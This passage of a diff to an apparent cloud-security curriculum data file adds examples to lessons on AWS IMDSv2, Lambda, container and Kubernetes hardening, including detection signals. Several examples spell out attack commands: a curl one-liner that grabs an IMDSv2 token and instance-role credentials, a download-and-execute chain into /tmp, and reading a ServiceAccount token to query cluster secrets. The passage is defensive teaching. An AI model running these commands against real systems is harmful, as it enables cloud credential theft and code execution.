+        "Setting `http_tokens = \"required\"` makes an unauthenticated SSRF `GET http://169.254.169.254/latest/meta-data/iam/security-credentials/` return `401 Unauthorized` instead of temporary AWS keys.",
+      tricky:
+        "Even with IMDSv2 required and `hop_limit = 1`, a container started with `hostNetwork: true` shares the host network namespace (0 L3 hops), so local RCE still receives the `TTL=1` `PUT` token and steals the EC2 node role.",
+    },
     standards: [
       "OWASP Top 10:2025 A01 (Broken Access Control / SSRF)",
       "OWASP Serverless Top 10",
@@ -1274,6 +1492,8 @@ resource "aws_iam_role_policy" "web_role" {
           "IMDSv2 rejects metadata requests lacking an `X-aws-ec2-metadata-token` obtained via an HTTP `PUT` call carrying `X-aws-ec2-metadata-token-ttl-seconds`. Setting `http_put_response_hop_limit = 1` sets the IP TTL of the IMDS `PUT` response packet to `1`, so the host bridge or NAT router decrements TTL to `0` and drops the token response before it can traverse back into a bridged container or downstream reverse proxy.",
         keyMechanism:
           "Requires stateful `PUT` + custom header capability plus `TTL=1` response-packet locality, defeating standard `GET` SSRF and proxy forwarding.",
+        example:
+          "A `PUT /latest/api/token` with `X-aws-ec2-metadata-token-ttl-seconds: 21600` returns a token packet with IP `TTL=1`; on a bridged Docker container (`docker0`), the host kernel decrements `TTL` to `0` and drops the reply before the container sees it.",
       },
       {
         title: "Residual Risks: Local RCE, Container Hop Limit & ECS 169.254.170.2",
@@ -1281,6 +1501,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Any attacker with local RCE can perform the `PUT` handshake directly, and containers sharing a bridge network with `hop_limit = 2` receive the host instance role token. Furthermore, the ECS task credentials endpoint (`http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI`) uses a `GET` endpoint authenticated by a per-task URI path rather than IMDSv2 `PUT` tokens, whereas EKS Pod Identity Agent (`169.254.170.23`) validates a projected `Authorization` token from disk.",
         keyMechanism:
           "Use IRSA / EKS Pod Identity or scoped ECS task roles alongside SSRF egress validation (Stage 1 #14) instead of treating IMDSv2 as a sole boundary.",
+        example:
+          "An SSRF bug inside an ECS task that can read environment variables or guess paths hits `GET http://169.254.170.2/v2/credentials/<uuid>` without any `PUT` handshake, because ECS task metadata does not use IMDSv2 tokens.",
       },
       {
         title: "Serverless Trigger & Function URL Authentication",
@@ -1288,6 +1510,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Lambda Function URLs, API Gateway routes, and S3/SQS event triggers often default to overly permissive invocation policies or unauthenticated access. Enforce AWS_IAM or JWT authorizers and validate event schemas to prevent event-injection attacks.",
         keyMechanism:
           "Explicit resource-based policies with aws:SourceArn / aws:SourceAccount prevent confused-deputy triggers.",
+        example:
+          "Changing `aws_lambda_function_url.authorization_type` from `NONE` to `AWS_IAM` rejects anonymous `curl https://<id>.lambda-url.us-east-1.on.aws/` with `403 Forbidden` unless signed with SigV4.",
       },
       {
         title: "Eliminating Secrets from Lambda Environment Variables",
@@ -1295,6 +1519,8 @@ resource "aws_iam_role_policy" "web_role" {
           "Anyone with lambda:GetFunctionConfiguration or read access to CloudFormation/Terraform state can read plaintext secrets stored in Lambda environment variables. Fetch short-lived secrets at runtime via KMS-backed Secrets Manager or SSM Parameter Store extensions.",
         keyMechanism:
           "AWS Parameters and Secrets Lambda Extension caches decrypted secrets in memory per execution environment rather than static env vars.",
+        example:
+          "Replacing `DB_PASSWORD` with `DB_SECRET_ARN` lets the Lambda function fetch the decrypted value from `http://localhost:2773/secretsmanager/get?secretId=...` using header `X-Aws-Parameters-Secrets-Token: $AWS_SESSION_TOKEN`.",
       },
     ],
     practicalExample: {
@@ -1381,16 +1607,22 @@ resource "aws_lambda_function" "processor" {
         title: "Legacy SDKs and Third-Party Agents Silently Fail on IMDSv2",
         detail:
           "Older AWS SDKs, Docker metadata probes, or monitoring agents may only support IMDSv1; track `MetadataNoToken` CloudWatch metrics before flipping `http_tokens` to `required` in production.",
+        example:
+          "Flipping `http_tokens = \"required\"` on a legacy fleet running `boto3 1.9` breaks credential refresh on boot until the `MetadataNoToken` CloudWatch metric drops to `0` after SDK upgrades.",
       },
       {
         title: "Lambda /tmp Directory and Global Variables Persist Across Warm Starts",
         detail:
           "Downloading customer files or decrypted tokens into `/tmp` or module-level globals without cleanup risks cross-invocation data leakage if tenant isolation fails.",
+        example:
+          "Tenant A's invocation writes `/tmp/invoice.pdf` and fails to unlink it; Tenant B's warm-start invocation 3 seconds later reads the leftover `/tmp/invoice.pdf`.",
       },
       {
         title: "Containers Using hostNetwork Bypass hop_limit = 1",
         detail:
           "Setting `http_put_response_hop_limit = 1` only drops the `PUT` response across an L3 bridge/NAT hop; containers running with `hostNetwork: true` or Docker `--network host` share the host network namespace and still receive `TTL=1` responses directly, so pair `hop_limit = 1` with Restricted Pod Security Standards.",
+        example:
+          "A daemon pod with `spec.hostNetwork: true` runs `curl -X PUT -H \"X-aws-ec2-metadata-token-ttl-seconds: 60\" http://169.254.169.254/latest/api/token` and succeeds despite `http_put_response_hop_limit = 1`.",
       },
     ],
     edgeCases: [
@@ -1400,6 +1632,8 @@ resource "aws_lambda_function" "processor" {
           "Teams assume IMDSv2 prevents all metadata credential theft, but an attacker with local RCE simply runs `curl -X PUT` to grab a token, or an SSRF bug hits the ECS task credentials endpoint at `169.254.170.2` (which uses `GET` with `$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI`, not IMDSv2 `PUT`).",
         mitigation:
           "Apply strict least privilege to every EC2/ECS/Lambda IAM role, enforce `hop_limit = 1`, and pair IMDSv2 with SSRF egress blocking on `169.254.0.0/16`.",
+        example:
+          "A local RCE shell simply runs `T=$(curl -sX PUT -H \"X-aws-ec2-metadata-token-ttl-seconds: 60\" http://169.254.169.254/latest/api/token); curl -H \"X-aws-ec2-metadata-token: $T\" http://169.254.169.254/latest/meta-data/iam/security-credentials/app-role`.",
       },
       {
         title: "HTTP Proxy Forwarding PUT Method and Custom Headers",
@@ -1407,6 +1641,8 @@ resource "aws_lambda_function" "processor" {
           "An SSRF vulnerability inside a misconfigured reverse proxy or headless browser allows the attacker to specify arbitrary HTTP methods (`PUT`) and headers (`X-aws-ec2-metadata-token-ttl-seconds`), defeating IMDSv2 method/header checks.",
         mitigation:
           "Block link-local `169.254.0.0/16` at the application URL validator (resolve-then-validate, Stage 1 #14) and host firewall.",
+        example:
+          "An SSRF in a server-side webhook tester that accepts user-chosen `method: \"PUT\"` and `headers: {\"X-aws-ec2-metadata-token-ttl-seconds\": \"21600\"}` fetches the IMDSv2 token directly unless `169.254.0.0/16` is blocked.",
       },
       {
         title: "Lambda Confused Deputy via Missing SourceAccount Condition",
@@ -1414,6 +1650,8 @@ resource "aws_lambda_function" "processor" {
           "A Lambda resource policy grants `s3.amazonaws.com` permission to invoke the function without `aws:SourceAccount` or `aws:SourceArn`, allowing another AWS account's bucket to trigger processing.",
         mitigation:
           "Always bind Lambda invoke resource policies to exact `aws:SourceArn` and `aws:SourceAccount` conditions.",
+        example:
+          "`aws lambda add-permission --principal s3.amazonaws.com --action lambda:InvokeFunction` without `--source-account` allows an external account's S3 bucket event to invoke your order-processing Lambda.",
       },
     ],
     detection: [
@@ -1421,16 +1659,22 @@ resource "aws_lambda_function" "processor" {
         source: "Amazon CloudWatch Metrics (AWS/EC2 MetadataNoToken & MetadataNoTokenRejected)",
         signal:
           "Non-zero `MetadataNoToken` confirms active unauthenticated IMDSv1 `GET` requests (legacy SDK or GET-SSRF probing); spikes in `MetadataNoTokenRejected` on IMDSv2-required instances flag active blocked IMDSv1 enumeration.",
+        example:
+          "CloudWatch alarm triggers when `AWS/EC2 MetadataNoTokenRejected` jumps from `0` to `47` in 5 minutes on `i-0f81c2`, flagging an active IMDSv1 SSRF scan against a hardened instance.",
       },
       {
         source: "Amazon GuardDuty & AWS CloudTrail (EC2 / STS Telemetry)",
         signal:
           "GuardDuty `UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.OutsideAWS` or `.InsideAWS` when temporary EC2/ECS/Lambda role credentials are used outside their originating host/account, plus CloudTrail `ec2:ModifyInstanceMetadataOptions` lowering `HttpTokens` to `optional` or raising `HttpPutResponseHopLimit`.",
+        example:
+          "GuardDuty fires `UnauthorizedAccess:IAMUser/InstanceCredentialExfiltration.OutsideAWS` for `ASIA...` credentials issued to `i-0f81c2` and replayed from `198.51.100.42`.",
       },
       {
         source: "AWS Config Managed Rules & CloudTrail Lambda Control-Plane Logs",
         signal:
           "`ec2-imdsv2-check` or `lambda-function-public-access-prohibited` reporting `NON_COMPLIANT`, or CloudTrail `lambda:CreateFunctionUrlConfig`/`UpdateFunctionUrlConfig` with `AuthType: NONE` and `lambda:AddPermission` granting `Principal: \"*\"` without `SourceAccount`.",
+        example:
+          "CloudTrail logs `eventName: \"CreateFunctionUrlConfig\"` with `requestParameters.authType: \"NONE\"` alongside AWS Config `lambda-function-public-access-prohibited: NON_COMPLIANT`.",
       },
     ],
     handsOnPractice: {
@@ -1457,6 +1701,12 @@ resource "aws_lambda_function" "processor" {
       "Shrink the container attack surface. Build minimal or distroless images with no shells or package managers. Run as a non-root UID (user identifier), mount a read-only root filesystem, drop all capabilities, and pin images by immutable sha256 digest.",
     mentalModel:
       "A container image carries the software supply chain and the runtime toolkit an attacker gets after RCE (remote code execution). A full Debian or Alpine userland gives attackers curl, tar, shells, and hundreds of unrelated CVEs. Running as UID 0 with default capabilities lets one process flaw change network or filesystem state. Distroless multi-stage builds, immutable sha256 digests, read-only filesystems, and non-root runtimes remove the attack tools and stop tag tampering.",
+    instantExamples: {
+      small:
+        "Switching `FROM golang:1.25` to a multi-stage `FROM gcr.io/distroless/static-debian12:nonroot@sha256:...` with `USER 65532:65532` and `--read-only --cap-drop=ALL` removes `/bin/sh`, `curl`, `gcc`, and root privileges in one build.",
+      tricky:
+        "Writing `USER nonroot` in a Dockerfile breaks Kubernetes pods with `runAsNonRoot: true` (`CreateContainerConfigError`) because kubelet cannot resolve username strings without a numeric UID like `USER 65532:65532`.",
+    },
     standards: [
       "CIS Docker Benchmark",
       "NIST SP 800-190 (Container Image Security)",
@@ -1470,6 +1720,8 @@ resource "aws_lambda_function" "processor" {
           "Compile code and install build dependencies in a builder stage, then copy only the compiled binary or minimal runtime assets into a distroless or scratch base image containing zero shells (/bin/sh), package managers, or curl/wget.",
         keyMechanism:
           "Removing interactive shells and package managers shrinks image CVE counts by 80-95% and prevents trivial curl | sh post-exploitation.",
+        example:
+          "Copying only `/out/api` into `distroless/static-debian12:nonroot` drops image size from `840 MB` (with `bash`, `apt`, and 110 OS CVEs) to `14 MB` where `execve(\"/bin/sh\")` fails with `ENOENT`.",
       },
       {
         title: "Non-Root UID Execution & Stripped Setuid Binaries",
@@ -1477,6 +1729,8 @@ resource "aws_lambda_function" "processor" {
           "Configure explicit high non-root UIDs/GIDs (such as 65532:65532) via USER instructions so an application exploit never starts with UID 0. Strip any residual setuid/setgid file bits during image assembly.",
         keyMechanism:
           "Non-root UIDs restrict filesystem writes inside the container and limit impact if a volume mount maps host paths.",
+        example:
+          "Running `COPY --chown=0:0 --chmod=0555 /out/api /api` and `USER 65532:65532` guarantees the app process cannot overwrite `/api` or escalate via setuid helpers even if a mounted path is writable.",
       },
       {
         title: "Read-Only RootFS & Dropping All Capabilities",
@@ -1484,6 +1738,8 @@ resource "aws_lambda_function" "processor" {
           "Run containers with readOnlyRootFilesystem: true, cap_drop: [ALL], and allowPrivilegeEscalation: false (no-new-privileges) so attackers cannot modify application binaries, drop webshells on disk, or abuse default Linux capabilities like CAP_NET_RAW.",
         keyMechanism:
           "Kernel overlayfs is mounted MS_RDONLY and PR_SET_NO_NEW_PRIVS blocks setuid/file-capability transitions.",
+        example:
+          "Starting a container with `--read-only --cap-drop=ALL --security-opt=no-new-privileges:true` makes an RCE write to `/app/backdoor.so` fail with `EROFS` and blocks raw-socket ARP/packet sniffing (`CAP_NET_RAW`).",
       },
       {
         title: "Immutable Digest Pinning vs. Mutable Tags",
@@ -1491,6 +1747,8 @@ resource "aws_lambda_function" "processor" {
           "Container tags (including version tags like :22-alpine or :latest) are mutable pointers that can be overwritten by compromised registries or upstream rebuilds. Pin FROM lines and deployment manifests by cryptographic sha256 digest.",
         keyMechanism:
           "Content-addressable image@sha256:... references guarantee bit-for-bit reproducible pulls verified against OCI manifest digests.",
+        example:
+          "Pinning `FROM gcr.io/distroless/static-debian12@sha256:6b2a...` instead of `:nonroot` ensures a compromised upstream mirror re-pushing the `:nonroot` tag fails digest verification on `docker pull`.",
       },
     ],
     practicalExample: {
@@ -1542,16 +1800,22 @@ ENTRYPOINT ["/api"]`,
         title: "Distroless Breaks Standard kubectl exec Debugging Workflows",
         detail:
           "Because distroless ships no shell or `ps`/`curl`, engineers cannot exec into crashed pods; adopt `kubectl debug` with ephemeral debug containers instead of re-adding `bash` to production images.",
+        example:
+          "`kubectl exec -it deploy/api -- /bin/sh` fails with `executable file not found in $PATH`; engineers instead run `kubectl debug -it pod/api --image=busybox --target=api` to inspect live processes.",
       },
       {
         title: "Scratch Images Lack CA Certificates and Timezone Data",
         detail:
           "Moving all the way to `FROM scratch` drops `/etc/ssl/certs/ca-certificates.crt` and `/etc/passwd`, breaking outbound TLS calls unless copied explicitly from the builder stage (`distroless/static` includes CA certs and a nonroot user).",
+        example:
+          "A Go service moved to `FROM scratch` crashes on its first HTTPS API call with `x509: certificate signed by unknown authority` because `/etc/ssl/certs/ca-certificates.crt` was not copied from the builder.",
       },
       {
         title: "Dynamic-Linking (glibc/CGO) Mismatches Crash distroless/static at Startup",
         detail:
           "`gcr.io/distroless/static-debian12` omits `libc.so.6`, so Go/Rust binaries built with `CGO_ENABLED=1` or native shared libraries fail immediately with `exec /api: no such file or directory`; keep `CGO_ENABLED=0` for static builds or switch to `distroless/cc-debian12` when glibc is required.",
+        example:
+          "Building without `CGO_ENABLED=0` dynamically links `/lib64/ld-linux-x86-64.so.2`, causing `distroless/static-debian12` to crash on startup with the misleading error `exec /api: no such file or directory`.",
       },
     ],
     edgeCases: [
@@ -1561,6 +1825,8 @@ ENTRYPOINT ["/api"]`,
           "A team switches to `gcr.io/distroless/static-debian12:nonroot` but leaves off the `@sha256:...` digest; an upstream supply-chain compromise or registry mirror rewrite can silently serve malicious layers under the same tag.",
         mitigation:
           "Always pin both Dockerfile `FROM` lines and Kubernetes container specs by immutable `@sha256:...` digest, enforced via admission control (Stage 5 #77).",
+        example:
+          "A Deployment specifying `image: ghcr.io/corp/api:v1.4.2` silently pulls a trojanized layer when an attacker with registry push rights overwrites the `v1.4.2` tag with a new manifest digest.",
       },
       {
         title: "Writable Mounted tmpfs/emptyDir Volumes Allowing Dropped Payloads",
@@ -1568,6 +1834,8 @@ ENTRYPOINT ["/api"]`,
           "Enabling `readOnlyRootFilesystem: true` protects `/app` and `/usr`, yet an application writing scratch files to a mounted `/tmp` `emptyDir` lets an attacker write and execute an ELF binary there.",
         mitigation:
           "Mount writable scratch directories with `noexec,nosuid,nodev` where supported, or block execution from writable paths via AppArmor/Tetragon LSM.",
+        example:
+          "Even with `readOnlyRootFilesystem: true`, an RCE writes an ELF binary to a mounted `/tmp` `emptyDir` (`curl -o /tmp/x && chmod +x /tmp/x && /tmp/x`) unless `/tmp` is mounted `noexec` or blocked by LSM.",
       },
       {
         title: "Dockerfile USER Non-Root Overridden at Runtime or Non-Numeric Username",
@@ -1575,6 +1843,8 @@ ENTRYPOINT ["/api"]`,
           "Running `docker run -u 0` or deploying to Kubernetes without `runAsNonRoot: true` silently overrides the Dockerfile `USER` directive, while a string `USER nonroot` causes kubelet `runAsNonRoot: true` to reject the pod with `CreateContainerConfigError` because kubelet cannot resolve non-numeric names.",
         mitigation:
           "Set numeric `USER 65532:65532` in the Dockerfile and enforce `runAsNonRoot: true` and `allowPrivilegeEscalation: false` at the Kubernetes PodSecurity/admission layer.",
+        example:
+          "An image built with `USER nonroot` fails kubelet admission under `runAsNonRoot: true` with `container has runAsNonRoot and image has non-numeric user (nonroot)`, while `docker run -u 0` silently restores UID `0`.",
       },
     ],
     detection: [
@@ -1582,16 +1852,22 @@ ENTRYPOINT ["/api"]`,
         source: "CI/CD Image & Dockerfile Scanners (Trivy / Grype / Hadolint)",
         signal:
           "Pipeline failures on unpinned `FROM` tags (`DL3006`), `USER root` (`DL3002`), residual setuid/setgid binaries (`find / -perm /6000`), or High/Critical fixable OS vulnerabilities in the final runtime stage.",
+        example:
+          "Hadolint fails CI with `Dockerfile:1 DL3006 warning: Always tag the version of an image explicitly` and `DL3002 warning: Last USER should not be root`, while Trivy reports `Total: 42 (HIGH: 29, CRITICAL: 13)` on `golang:1.25` vs `0` on distroless.",
       },
       {
         source: "Container Registry Continuous Vulnerability & Attestation Monitoring",
         signal:
           "Daily re-scans of deployed `@sha256:` digests alerting when a previously clean pinned image accumulates a newly disclosed CISA KEV CVE or lacks a valid Sigstore Cosign signature.",
+        example:
+          "Nightly registry scan alerts `Image ghcr.io/corp/api@sha256:6b2a... matched new CISA KEV CVE-2026-XXXX` or `cosign verify failed: no matching signatures`.",
       },
       {
         source: "Runtime Container Audit & eBPF Telemetry (Falco / Tetragon / CRI)",
         signal:
           "Containers starting with `uid=0`, `CAP_NET_RAW`/`CAP_SYS_ADMIN`, writable root filesystems (`overlayfs` writes to `/usr`, `/bin`, or `/api`), or any `/bin/sh` execution inside workloads expected to run distroless.",
+        example:
+          "Falco logs `Warning Unexpected shell in distroless workload (user=root container=api proc=/bin/sh image=ghcr.io/corp/api:latest)` when an unhardened image slips into production.",
       },
     ],
     handsOnPractice: {
@@ -1618,6 +1894,12 @@ ENTRYPOINT ["/api"]`,
       "Lock down Kubernetes clusters. Enforce the Restricted Pod Security Standards, least-privilege RBAC (Role-Based Access Control) per namespace with no auto-mounted tokens, default-deny NetworkPolicies, etcd encryption through a KMS (Key Management Service), and kube-bench CIS checks.",
     mentalModel:
       "Kubernetes defaults favor developer speed. Pods auto-mount ServiceAccount API tokens. Flat pod networking lets any pod probe control-plane or database ports. Permissive manifests can mount hostPath or run privileged. Hardening sets four rings of control: pod to node with the Restricted PSS (Pod Security Standards), pod to API server with least-privilege RBAC and token opt-out, pod to pod with default-deny NetworkPolicy, and control-plane data with etcd encryption plus mTLS.",
+    instantExamples: {
+      small:
+        "Labeling a namespace `pod-security.kubernetes.io/enforce: restricted` causes `kubectl apply` of a `privileged: true` or `hostPath: /` pod to fail immediately with `violates PodSecurity \"restricted:latest\"`.",
+      tricky:
+        "Deploying `NetworkPolicy` YAML on a cluster running basic Flannel silently accepts the object with zero errors while leaving every pod-to-pod port completely open.",
+    },
     standards: [
       "CIS Kubernetes Benchmark",
       "Kubernetes Pod Security Standards (Restricted)",
@@ -1631,6 +1913,8 @@ ENTRYPOINT ["/api"]`,
           "Enforce the built-in Pod Security Admission (PSA) Restricted profile via namespace labels to block privileged containers, hostPath, hostNetwork, hostPID/IPC, privilege escalation, and root execution before pods schedule.",
         keyMechanism:
           "Built-in API server admission checks pod-security.kubernetes.io/enforce=restricted without requiring external webhooks.",
+        example:
+          "With `pod-security.kubernetes.io/enforce: restricted`, a pod missing `allowPrivilegeEscalation: false`, `capabilities.drop: [\"ALL\"]`, or `seccompProfile.type: RuntimeDefault` is rejected synchronously by kube-apiserver.",
       },
       {
         title: "Least-Privilege RBAC & ServiceAccount Token Opt-Out",
@@ -1638,6 +1922,8 @@ ENTRYPOINT ["/api"]`,
           "Avoid cluster-admin or wildcard verb/resource bindings. Bind roles per namespace to exact verbs (get/list) and resource names, and set automountServiceAccountToken: false by default so compromised pods have no API credential.",
         keyMechanism:
           "RBAC SubjectAccessReview evaluates explicit Role/RoleBinding rules; opting out omits the projected ServiceAccount JWT volume entirely.",
+        example:
+          "Setting `automountServiceAccountToken: false` on the `default` ServiceAccount removes `/var/run/secrets/kubernetes.io/serviceaccount/token`, so a path-traversal bug cannot read a cluster JWT.",
       },
       {
         title: "Default-Deny NetworkPolicies & Control-Plane Isolation",
@@ -1645,6 +1931,8 @@ ENTRYPOINT ["/api"]`,
           "Deploy default-deny ingress and egress NetworkPolicies per namespace on a policy-aware CNI (Cilium or Calico), explicitly permitting only required DNS (UDP/TCP 53) and service-to-service ports while blocking access to node metadata IPs.",
         keyMechanism:
           "CNI eBPF/iptables rules enforce pod selector and CIDR policies at the veth/socket layer.",
+        example:
+          "A `default-deny-all` `NetworkPolicy` with `podSelector: {}` blocks a compromised web pod from curling `http://169.254.169.254` or scanning `payments-db:5432` while an explicit rule permits CoreDNS on port `53`.",
       },
       {
         title: "etcd KMS Encryption, Control-Plane mTLS & kube-bench",
@@ -1652,6 +1940,8 @@ ENTRYPOINT ["/api"]`,
           "Restrict etcd to mutual TLS communication from the API server only, encrypt Kubernetes Secrets at rest using KMS v2 envelope encryption, disable anonymous API server auth, and continuously audit control-plane flags with kube-bench.",
         keyMechanism:
           "API server EncryptionConfiguration wraps Secret DEKs with an external KMS KEK before persisting protobuf blobs into etcd.",
+        example:
+          "With `kms` v2 configured in `--encryption-provider-config`, reading `/registry/secrets/payments/db-creds` directly from `etcdctl get` returns `k8s:enc:kms:v2:...` ciphertext instead of base64 plaintext.",
       },
     ],
     practicalExample: {
@@ -1786,16 +2076,22 @@ spec:
         title: "Pod Security Admission Ignores Existing Running Pods Until Restart",
         detail:
           "Applying the `enforce=restricted` label blocks new non-compliant pods immediately, but already-running privileged pods remain alive until drained or recreated.",
+        example:
+          "Labeling `payments` with `enforce=restricted` prints warnings for existing pods but leaves an already-running `privileged: true` `legacy-worker` alive until manually evicted or rolled.",
       },
       {
         title: "Default-Deny Egress Without a DNS Rule Breaks All Service Discovery",
         detail:
           "Applying an empty Egress `NetworkPolicy` drops UDP/TCP port 53 to `kube-dns`/CoreDNS, causing immediate application timeouts unless an explicit `kube-system` DNS allow rule is paired.",
+        example:
+          "Applying `policyTypes: [\"Egress\"]` with no `egress:` block causes every pod in `payments` to fail with `lookup postgres.payments.svc.cluster.local: i/o timeout` because UDP/TCP `53` to `kube-dns` is dropped.",
       },
       {
         title: "Enabling KMS v2 Encryption Does Not Re-Encrypt Existing etcd Secrets",
         detail:
           "Updating kube-apiserver `--encryption-provider-config` to KMS v2 only encrypts newly created or modified Secrets; existing Secrets remain in their previous encoding in etcd until operators rewrite them with `kubectl get secrets --all-namespaces -o json | kubectl replace -f -`.",
+        example:
+          "After restarting kube-apiserver with KMS v2 enabled, `etcdctl get /registry/secrets/payments/old-key` still shows base64 plaintext until `kubectl get secrets -A -o json | kubectl replace -f -` rewrites it.",
       },
     ],
     edgeCases: [
@@ -1805,6 +2101,8 @@ spec:
           "By default, Kubernetes mounts a ServiceAccount token into every pod even when the app never calls the Kubernetes API; a path traversal or SSRF/RCE lets attackers steal that JWT and enumerate cluster secrets or permissions.",
         mitigation:
           "Disable `automountServiceAccountToken: false` on the default ServiceAccount in every namespace and enforce it via admission control for non-controller pods.",
+        example:
+          "A stateless frontend pod with a file-read bug reads `/var/run/secrets/kubernetes.io/serviceaccount/token` and queries `GET https://kubernetes.default.svc/api/v1/namespaces/payments/secrets`.",
       },
       {
         title: "NetworkPolicy Manifests Silently Ignored by Non-Enforcing CNIs",
@@ -1812,6 +2110,8 @@ spec:
           "Teams deploy `NetworkPolicy` YAML objects onto a cluster running basic Flannel or AWS VPC CNI without network policy enforcement enabled, creating false confidence while all east-west ports stay wide open.",
         mitigation:
           "Verify CNI policy enforcement (Cilium, Calico, or AWS VPC CNI Network Policy mode) by running automated cross-pod `curl` failure checks in CI.",
+        example:
+          "`kubectl get netpol -n payments` lists `default-deny-all`, yet `kubectl exec web -- curl -m 2 http://admin-api.internal:8080` still returns `200 OK` because the cluster CNI lacks policy enforcement.",
       },
       {
         title: "etcd Secret Encryption Using Local Static AES Keys",
@@ -1819,6 +2119,8 @@ spec:
           "Configuring `EncryptionConfiguration` with a static `secretbox`/`aescbc` key stored on the control-plane filesystem protects raw etcd snapshots off-host, but anyone compromising control-plane disk access reads the key alongside etcd.",
         mitigation:
           "Use KMS v2 envelope encryption backed by cloud KMS or an external HSM so key material never resides statically on control-plane disks.",
+        example:
+          "An attacker who escapes to a control-plane node reads `/etc/kubernetes/enc/encryption-config.yaml` and `/var/lib/etcd/member/snap/db` from the same disk, decrypting every Secret offline.",
       },
     ],
     detection: [
@@ -1826,16 +2128,22 @@ spec:
         source: "Kubernetes API Server Audit Logs",
         signal:
           "`pod-security.kubernetes.io/audit-violations` annotations, denied or suspicious `create` requests for `privileged: true` or `hostPath`, anomalous `pods/exec` or `secrets` `list` calls from workload ServiceAccounts, and `ClusterRoleBinding` creations granting `cluster-admin` or wildcard `*` verbs.",
+        example:
+          "K8s Audit JSON logs `verb: \"create\", objectRef.resource: \"pods\", responseStatus.code: 403, annotations[\"pod-security.kubernetes.io/audit-violations\"]: \"privileged (container \\\"worker\\\" must not set securityContext.privileged=true)\"`.",
       },
       {
         source: "CNI NetworkPolicy Flow Logs (Cilium Hubble / Calico Flow Logs)",
         signal:
           "`DROPPED` / `Policy denied` egress flows from workload pods attempting to reach node metadata (`169.254.169.254`), the Kubernetes API service (`443`), or unauthorized cross-namespace database ports.",
+        example:
+          "Hubble flow log emits `verdict: DROPPED, drop_reason: POLICY_DENIED, source: payments/payments-worker, destination: 169.254.169.254:80`.",
       },
       {
         source: "CIS Kubernetes & Cluster Posture Scanners (kube-bench / Kubescape)",
         signal:
           "Control-plane flag drift such as `--anonymous-auth=true`, missing `--encryption-provider-config` (KMS v2), `--peer-client-cert-auth=false` on etcd, or workload namespaces lacking `pod-security.kubernetes.io/enforce=restricted`.",
+        example:
+          "`kube-bench` outputs `[FAIL] 1.2.1 Ensure that the --anonymous-auth argument is set to false` and `[FAIL] 1.2.28 Ensure that the --encryption-provider-config argument is set as appropriate`.",
       },
     ],
     handsOnPractice: {
@@ -1862,6 +2170,12 @@ spec:
       "Intercept Kubernetes API requests before they reach etcd. Use OPA Gatekeeper, Kyverno, or the native CEL ValidatingAdmissionPolicy to block unsigned images, unapproved registries, mutable tags, and unsafe manifests.",
     mentalModel:
       "CI checks before a merge cannot stop a direct `kubectl apply`, a stolen CI token, or a Helm change made inside the cluster. Dynamic Admission Control sits in the Kubernetes API server path, between authentication and etcd persistence. Mutating webhooks normalize defaults first. Validating webhooks, or native in-process CEL (Common Expression Language) policies, then enforce rules that no workload can bypass before the object becomes cluster state.",
+    instantExamples: {
+      small:
+        "A Kyverno or Gatekeeper rule rejects `kubectl apply` of `image: docker.io/library/nginx:latest` with `403 Forbidden: Image must be pinned by @sha256: from ghcr.io/corp/` before etcd persists it.",
+      tricky:
+        "Attaching `kubectl debug pod/payments-api --image=alpine:latest` creates an `ephemeralContainer` via `UPDATE pods/ephemeralcontainers`, bypassing admission rules that only inspect `CREATE` on `containers`.",
+    },
     standards: [
       "Kubernetes Dynamic Admission Control Architecture",
       "NSA/CISA Kubernetes Hardening Guide",
@@ -1875,6 +2189,8 @@ spec:
           "The API server executes MutatingAdmissionWebhooks sequentially before ValidatingAdmissionWebhooks and built-in Pod Security Admission. Native ValidatingAdmissionPolicy (CEL) runs directly inside kube-apiserver with zero webhook network latency or crash-loop risk for standard manifest checks.",
         keyMechanism:
           "API admission pipeline runs Schema -> Mutating Webhooks -> Object Schema Validation -> Validating Webhooks / CEL -> etcd.",
+        example:
+          "A native CEL `ValidatingAdmissionPolicy` evaluating `object.spec.containers.all(c, c.image.startsWith('ghcr.io/corp/'))` runs inside kube-apiserver in <1ms with zero external webhook pods to crash.",
       },
       {
         title: "OPA Gatekeeper ConstraintTemplates & Rego Logic",
@@ -1882,6 +2198,8 @@ spec:
           "OPA Gatekeeper separates reusable Rego policy logic (ConstraintTemplate) from parameterized cluster targets (Constraint). Rego excels at expressive cross-field checks and referential policies (such as ensuring unique Ingress hostnames across namespaces).",
         keyMechanism:
           "Gatekeeper syncs cluster resources into OPA cache and evaluates Rego violation rules against AdmissionReview JSON payloads.",
+        example:
+          "One `K8sUniqueIngressHost` `ConstraintTemplate` checks cached Ingress objects across all namespaces and denies a second team trying to claim `api.corp.test` in another namespace.",
       },
       {
         title: "Kyverno YAML-Native Policies & Image Signature Verification",
@@ -1889,6 +2207,8 @@ spec:
           "Kyverno expresses validation, mutation, resource generation (such as auto-creating NetworkPolicies on new namespaces), and Sigstore Cosign signature/attestation verification in declarative Kubernetes YAML without requiring a separate policy language.",
         keyMechanism:
           "Kyverno verifies image digests against Fulcio/Rekor or public keys during AdmissionReview and mutates tags to resolved sha256 digests.",
+        example:
+          "A Kyverno `verifyImages` rule checks Cosign keyless OIDC signatures in Rekor and mutates `ghcr.io/corp/api:v2` into `ghcr.io/corp/api@sha256:9e1c...` before Pod scheduling.",
       },
       {
         title: "Safe Audit-to-Enforce Rollouts & Webhook High Availability",
@@ -1896,6 +2216,8 @@ spec:
           "Always roll out new policies in Audit/Warn mode first so existing workloads are inventoried before turning on Enforce/Deny. Configure multi-replica webhook pods, PodDisruptionBudgets, and namespace exclusions for kube-system to avoid cluster lockouts.",
         keyMechanism:
           "Scoped namespaceSelector and objectSelector rules prevent webhooks from blocking control-plane recovery pods.",
+        example:
+          "Launching with `enforcementAction: dryrun` and excluding `kubernetes.io/metadata.name: kube-system` lets teams clean up 18 legacy workloads before flipping to `deny` without risking CoreDNS recovery.",
       },
     ],
     practicalExample: {
@@ -1990,16 +2312,22 @@ all_containers contains c if { some c in object.get(pod_spec, "ephemeralContaine
         title: "Checking Only Pod Objects Breaks GitOps Silently at ReplicaSet Time",
         detail:
           "If an admission policy targets `Pod` instead of `Deployment`/`StatefulSet`/`CronJob`, the `Deployment` applies cleanly while the underlying `ReplicaSet` silently fails to create Pods.",
+        example:
+          "Argo CD shows the `Deployment` resource `Synced`, while `kubectl describe rs` reveals `Error creating: admission webhook denied the request` and zero pods ever start.",
       },
       {
